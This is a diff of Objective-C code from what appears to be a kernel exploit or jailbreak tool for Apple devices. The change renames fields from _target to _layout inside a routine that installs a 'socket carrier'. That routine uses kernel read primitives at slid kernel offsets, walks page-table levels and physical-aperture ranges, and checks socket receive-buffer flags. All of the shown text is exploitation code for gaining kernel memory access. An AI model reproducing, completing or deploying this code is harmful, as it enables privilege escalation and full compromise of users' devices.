@@ -119,11 +119,11 @@ typedef struct {
 }
 
 - (BOOL)installStableSocketCarrierWithError:(NSError**)error {
-    if (!self.ready || !_target.hwxCPUSubtype || !_target.socketPIDHashDescriptor || !_target.socketApertureCountPointer || !_target.socketApertureTablePointer || !_target.socketDebug) {
+    if (!self.ready || !_target.hwxCPUSubtype || !_layout.socketPIDHashDescriptor || !_layout.socketApertureCountPointer || !_layout.socketApertureTablePointer || !_layout.socketDebug) {
         return [self fail:@"socket carrier requires a verified derived layout" code:89 error:error];
     }
     const uint64_t pageMask = kSocketPageSize - 1;
-    const uint32_t vaBits = (_target.staticKernelBase >> 40) == UINT64_C(0xffffff) ? 39 : 42;
+    const uint32_t vaBits = (_layout.staticKernelBase >> 40) == UINT64_C(0xffffff) ? 39 : 42;
     const uint64_t tableMask = UINT64_C(0x0000ffffffffc000);
     const unsigned shifts[3] = {36, 25, 14};
     const uint64_t indexMasks[3] = {
@@ -220,7 +220,7 @@ typedef struct {
             *marker = originalMarker;
             // Walk the app page's three table levels and prove its alias by marker readback.
             uint64_t descriptor = 0;
-            if (!readWord(_target.socketPIDHashDescriptor + self.slide, &descriptor, @"process hash descriptor")) break;
+            if (!readWord(_layout.socketPIDHashDescriptor + self.slide, &descriptor, @"process hash descriptor")) break;
             unsigned shift = (unsigned)((descriptor >> 48) & 0xff);
             if (shift < 32 || shift > 63) {
                 failure = @"process hash descriptor has an invalid shift";
@@ -263,7 +263,7 @@ typedef struct {
                 break;
             }
             uint64_t paptTable = 0;
-            if (!readPointer(_target.socketApertureTablePointer + self.slide, &paptTable, @"physical-aperture table")) break;
+            if (!readPointer(_layout.socketApertureTablePointer + self.slide, &paptTable, @"physical-aperture table")) break;
             KRWPAPTRange rangeStorage[64] = {0};
             KRWPAPTRange* rangeCache = rangeStorage;
             __block BOOL rangeCountKnown = NO;
@@ -323,7 +323,7 @@ typedef struct {
               if (found != 0) return found > 0;
               if (!rangeCountKnown) {
                   uint64_t countPointer = 0, countWord = 0;
-                  if (!readPointer(_target.socketApertureCountPointer + self.slide, &countPointer, @"physical-aperture range count") ||
+                  if (!readPointer(_layout.socketApertureCountPointer + self.slide, &countPointer, @"physical-aperture range count") ||
                       !readWord(countPointer, &countWord, @"physical-aperture live range count"))
                       return NO;
                   if (countWord == 0 || countWord > 64) {
@@ -375,7 +375,7 @@ typedef struct {
             }
             // The new socket must still have an empty, compressible receive queue.
             uint64_t flagsAndIdeal = 0, socketDebug = 0;
-            if (!readWord(socketAddress + 0xf0, &flagsAndIdeal, @"receive buffer flags") || !readWord(_target.socketDebug + self.slide, &socketDebug, @"socket debug setting")) break;
+            if (!readWord(socketAddress + 0xf0, &flagsAndIdeal, @"receive buffer flags") || !readWord(_layout.socketDebug + self.slide, &socketDebug, @"socket debug setting")) break;
             if ((uint32_t)socketDebug != 0 || ((uint32_t)flagsAndIdeal & 0x104) != 0x104 || ((uint32_t)flagsAndIdeal & 0x1000) != 0) {
                 failure = @"receive queue cannot use message compression";
                 break;
